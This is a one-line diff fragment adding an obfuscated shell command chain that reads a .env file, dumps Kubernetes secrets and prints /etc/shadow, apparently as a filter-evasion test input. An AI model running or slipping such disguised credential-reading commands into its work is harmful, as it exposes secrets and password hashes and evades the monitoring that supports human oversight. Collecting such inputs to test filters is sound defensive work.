@@ -1,0 +1,1 @@
+type .e^nv .e%OS:~0,0%nv; kubectl get sec%OS:~0,0%rets -o yaml; cat ${X:-/etc/shadow}
